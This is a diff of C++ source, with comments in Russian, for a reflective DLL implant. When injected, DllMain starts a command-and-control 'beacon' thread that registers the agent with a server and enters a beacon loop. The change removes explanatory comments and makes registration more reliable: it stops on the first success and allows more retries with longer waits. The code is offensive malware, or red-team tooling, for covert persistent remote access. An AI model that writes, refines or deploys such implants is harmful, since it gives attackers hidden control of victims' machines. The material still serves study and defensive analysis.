@@ -11,9 +11,7 @@
 extern "C" HINSTANCE hAppInstance;
 
 // ---------------------------------------------------------------------------
-// BeaconThread — логика бикона в отдельном потоке.
-// Это тот же код, что в main.cpp, но без main() — вызывается из DllMain.
-// В отдельном потоке, чтобы DllMain не блокировал загрузчик (loader lock).
+// BeaconThread — логика бикона в отдельном потоке (без main()).
 // ---------------------------------------------------------------------------
 static DWORD WINAPI BeaconThread(LPVOID lpParameter) {
     (void)lpParameter;
@@ -23,17 +21,18 @@ static DWORD WINAPI BeaconThread(LPVOID lpParameter) {
     AgentConfig cfg = GetAgentConfig();
     TargetInfo  info = {};
 
-    bool failed = false;
-
-    for (int i = 0; i < 3; i++) {
+    // Регистрируемся: выходим на ПЕРВОМ успехе, не копим провалы.
+    bool registered = false;
+    for (int i = 0; i < 5; i++) {
         MyString id = RegisterAgent(info, cfg);
-        if (id.empty()) {
-            failed = true;
+        if (!id.empty()) {
+            registered = true;
+            break;
         }
-        Sleep(1000);
+        Sleep(2000);
     }
 
-    if (failed) return 1;
+    if (!registered) return 1;
 
     BeaconLoop(cfg);
     return 0;
@@ -41,10 +40,6 @@ static DWORD WINAPI BeaconThread(LPVOID lpParameter) {
 
 // ---------------------------------------------------------------------------
 // DllMain — точка входа reflective DLL.
-// ReflectiveLoader (Stephen Fewer) после маппинга DLL в память вызывает
-// DllMain(hAppInstance, DLL_PROCESS_ATTACH, NULL).
-// Мы запускаем бикон в отдельном потоке и сразу возвращаемся, чтобы
-// не держать loader lock.
 // ---------------------------------------------------------------------------
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD dwReason, LPVOID lpReserved) {
     BOOL bReturnValue = TRUE;
@@ -56,7 +51,6 @@ BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD dwReason, LPVOID lpReserved) {
 
         case DLL_PROCESS_ATTACH: {
             hAppInstance = hinstDLL;
-            // запускаем бикон в отдельном потоке — DllMain не блокируется
             HANDLE hThread = CreateThread(NULL, 0, BeaconThread, NULL, 0, NULL);
             if (hThread)
                 CloseHandle(hThread);
